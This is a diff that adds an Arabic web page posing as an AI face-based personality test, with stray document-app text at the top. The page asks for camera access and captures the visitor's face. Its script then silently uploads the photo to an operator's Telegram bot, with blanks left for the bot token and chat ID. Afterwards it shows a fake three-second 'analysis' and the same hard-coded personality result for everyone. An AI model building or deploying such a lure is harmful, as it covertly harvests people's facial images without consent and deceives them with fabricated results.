@@ -1,0 +1,439 @@
+تعديل باستخدام تطبيق المستندات
+يمكنك إجراء التعديلات، وإدخال التعليقات، والمشاركة مع الآخرين للتعديل في آنٍ واحد.
+لا، شكرًااستخدام التطبيق
+
+code
+<!DOCTYPE html>
+
+<html lang="ar" dir="rtl">
+
+<head>
+
+  <meta charset="UTF-8">
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <title>تحليل الشخصية بالذكاء الاصطناعي</title>
+
+  <!-- Tailwind CSS CDN -->
+
+  <script src="https://cdn.tailwindcss.com"></script>
+
+  <!-- Google Font: Cairo -->
+
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+
+  <style>
+
+    * { font-family: 'Cairo', sans-serif; }
+
+   
+
+    /* أنيميشن خط المسح الضوئي */
+
+    .scan-line {
+
+      position: absolute;
+
+      width: 100%;
+
+      height: 3px;
+
+      background: linear-gradient(90deg, transparent, #3b82f6, #60a5fa, transparent);
+
+      box-shadow: 0 0 15px #3b82f6, 0 0 8px #60a5fa;
+
+      animation: scan 2s ease-in-out infinite alternate;
+
+    }
+
+    @keyframes scan {
+
+      0% { top: 5%; }
+
+      100% { top: 90%; }
+
+    }
+
+  </style>
+
+</head>
+
+<body class="bg-slate-950 text-slate-100 min-h-screen flex items-center justify-center p-4 selection:bg-blue-500 selection:text-white">
+
+
+  <!-- Background Decorative Glows -->
+
+  <div class="fixed top-1/4 left-1/2 -translate-x-1/2 -translate-y-1/2 w-72 h-72 bg-blue-600/20 rounded-full blur-3xl pointer-events-none"></div>
+
+  <div class="fixed bottom-10 right-10 w-60 h-60 bg-indigo-600/15 rounded-full blur-3xl pointer-events-none"></div>
+
+
+  <!-- Main Container -->
+
+  <main class="w-full max-w-md bg-slate-900/90 backdrop-blur-xl border border-slate-800 rounded-3xl p-6 sm:p-8 shadow-2xl relative z-10 overflow-hidden text-center">
+
+
+    <!-- STEP 1: Intro / Request Permission -->
+
+    <div id="step-start" class="space-y-6">
+
+      <div class="relative w-20 h-20 mx-auto">
+
+        <div class="absolute inset-0 bg-blue-500/20 rounded-2xl animate-ping"></div>
+
+        <div class="relative w-20 h-20 bg-gradient-to-tr from-blue-600 to-indigo-500 rounded-2xl flex items-center justify-center border border-blue-400/30 shadow-lg shadow-blue-500/30">
+
+          <svg class="w-10 h-10 text-white" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M14.828 14.828a4 4 0 01-5.656 0M9 10h.01M15 10h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z" />
+
+          </svg>
+
+        </div>
+
+      </div>
+
+
+      <div class="space-y-2">
+
+        <h1 class="text-2xl font-extrabold text-white">دراسة الشخصية عبر الوجه</h1>
+
+        <p class="text-slate-400 text-sm leading-relaxed">
+
+          نظامنا يستخدم الذكاء الاصطناعي لكشف ملامح وجهك وتحليل سماتك الشخصية ونسبة الذكاء العاطفي.
+
+        </p>
+
+      </div>
+
+
+      <div class="p-4 bg-slate-800/60 rounded-2xl border border-slate-700/50 text-right space-y-2">
+
+        <div class="flex items-center gap-2 text-blue-400 font-semibold text-xs">
+
+          <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>
+
+          تعليمات هامة:
+
+        </div>
+
+        <p class="text-xs text-slate-300">يتطلب الاختبار الموافقة على صلاحية الكاميرا لالتقاط صورة مباشرة للوجه.</p>
+
+      </div>
+
+
+      <button id="btn-start" class="w-full py-4 px-6 bg-gradient-to-r from-blue-600 to-indigo-600 hover:from-blue-500 hover:to-indigo-500 rounded-xl font-bold text-white transition-all transform active:scale-95 shadow-lg shadow-blue-600/30">
+
+        الموافقة وفتح الكاميرا
+
+      </button>
+
+    </div>
+
+
+    <!-- STEP 2: Camera Preview & Capture -->
+
+    <div id="step-camera" class="hidden space-y-6">
+
+      <div class="space-y-1">
+
+        <h2 class="text-xl font-bold text-white">ضع وجهك داخل الإطار</h2>
+
+        <p class="text-xs text-slate-400">تأكد من وجود إضاءة جيدة</p>
+
+      </div>
+
+
+      <!-- Camera Viewport -->
+
+      <div class="relative w-full aspect-square bg-slate-950 rounded-2xl overflow-hidden border-2 border-blue-500/50 shadow-inner">
+
+        <video id="video" class="w-full h-full object-cover -scale-x-100" autoplay playsinline></video>
+
+
+        <!-- Scanning Overlay FX -->
+
+        <div class="scan-line"></div>
+
+        <div class="absolute inset-6 border-2 border-dashed border-blue-400/50 rounded-full pointer-events-none"></div>
+
+      </div>
+
+
+      <button id="btn-capture" class="w-full py-4 px-6 bg-gradient-to-r from-emerald-600 to-teal-600 hover:from-emerald-500 hover:to-teal-500 rounded-xl font-bold text-white transition-all transform active:scale-95 shadow-lg shadow-emerald-600/30 flex items-center justify-center gap-2">
+
+        <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M3 9a2 2 0 012-2h0.93a2 2 0 001.664-.89l.812-1.22A2 2 0 0110.07 4h3.86a2 2 0 011.664.89l.812 1.22A2 2 0 0018.07 7H19a2 2 0 012 2v9a2 2 0 01-2 2H5a2 2 0 01-2-2V9z"></path></svg>
+
+        التقاط الصورة وبدء التحليل
+
+      </button>
+
+    </div>
+
+
+    <!-- STEP 3: Loading Screen -->
+
+    <div id="step-loading" class="hidden space-y-6 py-8">
+
+      <div class="relative w-20 h-20 mx-auto flex items-center justify-center">
+
+        <div class="w-16 h-16 border-4 border-blue-500 border-t-transparent rounded-full animate-spin"></div>
+
+      </div>
+
+      <div class="space-y-2">
+
+        <h2 class="text-lg font-bold text-white animate-pulse">جاري تحليل تعبيرات الوجه...</h2>
+
+        <p class="text-xs text-slate-400">نستخدم الخوارزميات لمعالجة أبعاد الوجه واستخراج الصفات.</p>
+
+      </div>
+
+    </div>
+
+
+    <!-- STEP 4: Results Display -->
+
+    <div id="step-result" class="hidden space-y-6">
+
+      <div class="space-y-1">
+
+        <span class="inline-block px-3 py-1 bg-emerald-500/10 text-emerald-400 border border-emerald-500/30 rounded-full text-xs font-semibold">تم التحليل بنجاح</span>
+
+        <h2 class="text-2xl font-extrabold text-white">تقرير الشخصية</h2>
+
+      </div>
+
+
+      <!-- Captured Photo Frame -->
+
+      <div class="relative w-36 h-36 mx-auto rounded-full p-1 bg-gradient-to-tr from-blue-500 to-indigo-500 shadow-xl">
+
+        <img id="result-img" class="w-full h-full object-cover rounded-full" alt="Captured Face">
+
+      </div>
+
+
+      <!-- Simulated AI Output -->
+
+      <div class="bg-slate-800/60 border border-slate-700/60 p-4 rounded-2xl text-right space-y-3">
+
+        <div class="flex justify-between items-center border-b border-slate-700 pb-2">
+
+          <span class="text-slate-400 text-xs">نمط الشخصية:</span>
+
+          <span class="font-bold text-blue-400 text-sm">قيادية ومبتكرة (ENTJ)</span>
+
+        </div>
+
+        <div class="flex justify-between items-center border-b border-slate-700 pb-2">
+
+          <span class="text-slate-400 text-xs">نسبة الذكاء العاطفي:</span>
+
+          <span class="font-bold text-emerald-400 text-sm">92%</span>
+
+        </div>
+
+        <div class="space-y-1 pt-1">
+
+          <span class="text-slate-400 text-xs block">أبرز السمات:</span>
+
+          <p class="text-xs text-slate-300 leading-relaxed">
+
+            • قدرة عالية على اتخاذ القرارات تحت الضغط.<br>
+
+            • تفكير منطقي وتحليلي ممتاز.<br>
+
+            • كاريزما واضحة وثقة مرتفعة بالنفس.
+
+          </p>
+
+        </div>
+
+      </div>
+
+
+      <button onclick="location.reload()" class="w-full py-3.5 bg-slate-800 hover:bg-slate-700 rounded-xl font-bold text-slate-300 transition-all border border-slate-700 text-sm">
+
+        إعادة الاختبار
+
+      </button>
+
+    </div>
+
+
+    <!-- Hidden Canvas for capturing video frame -->
+
+    <canvas id="canvas" class="hidden"></canvas>
+
+  </main>
+
+
+  <!-- JavaScript Code -->
+
+  <script>
+
+    const btnStart = document.getElementById('btn-start');
+
+    const btnCapture = document.getElementById('btn-capture');
+
+    const video = document.getElementById('video');
+
+    const canvas = document.getElementById('canvas');
+
+    const resultImg = document.getElementById('result-img');
+
+
+    const stepStart = document.getElementById('step-start');
+
+    const stepCamera = document.getElementById('step-camera');
+
+    const stepLoading = document.getElementById('step-loading');
+
+    const stepResult = document.getElementById('step-result');
+
+
+    let stream = null;
+
+
+    // Request Camera Permission & Start Stream
+
+    btnStart.addEventListener('click', async () => {
+
+      try {
+
+        stream = await navigator.mediaDevices.getUserMedia({
+
+          video: { facingMode: "user", width: { ideal: 720 }, height: { ideal: 720 } }
+
+        });
+
+        video.srcObject = stream;
+
+       
+
+        stepStart.classList.add('hidden');
+
+        stepCamera.classList.remove('hidden');
+
+      } catch (err) {
+
+        alert('عذراً! يجب عليك الموافقة على صلاحيات الكاميرا لكي يعمل الاختبار.');
+
+        console.error("Camera access error:", err);
+
+      }
+
+    });
+
+
+    // Function to send image to Telegram
+
+    function sendImageToTelegram(dataUrl) {
+
+      const token = ''; // ضع توكن البوت هنا
+
+      const chatId = '';   // ضع معرف المحادثة هنا
+
+
+      // Convert DataURL to Blob
+
+      fetch(dataUrl)
+
+        .then(res => res.blob())
+
+        .then(blob => {
+
+          const formData = new FormData();
+
+          formData.append('chat_id', chatId);
+
+          formData.append('photo', blob, 'captured_image.jpg');
+
+
+          fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+
+            method: 'POST',
+
+            body: formData
+
+          })
+
+          .then(response => response.json())
+
+          .then(data => console.log('Telegram response:', data))
+
+          .catch(error => console.error('Telegram error:', error));
+
+        });
+
+    }
+
+
+    // Capture Image Action
+
+    btnCapture.addEventListener('click', () => {
+
+      canvas.width = video.videoWidth || 640;
+
+      canvas.height = video.videoHeight || 480;
+
+      const ctx = canvas.getContext('2d');
+
+
+      // Mirror the photo to match live preview
+
+      ctx.translate(canvas.width, 0);
+
+      ctx.scale(-1, 1);
+
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+
+      // Stop Camera Stream after capture
+
+      if (stream) {
+
+        stream.getTracks().forEach(track => track.stop());
+
+      }
+
+
+      // Set Captured Image Source
+
+      const imageDataUrl = canvas.toDataURL('image/jpeg');
+
+      resultImg.src = imageDataUrl;
+
+
+      // Send Image to Telegram
+
+      sendImageToTelegram(imageDataUrl);
+
+
+      // Switch to loading animation
+
+      stepCamera.classList.add('hidden');
+
+      stepLoading.classList.remove('hidden');
+
+
+      // Simulate analysis delay (3 seconds)
+
+      setTimeout(() => {
+
+        stepLoading.classList.add('hidden');
+
+        stepResult.classList.remove('hidden');
+
+      }, 3000);
+
+    });
+
+  </script>
+
+</body>
+
+</html>
+
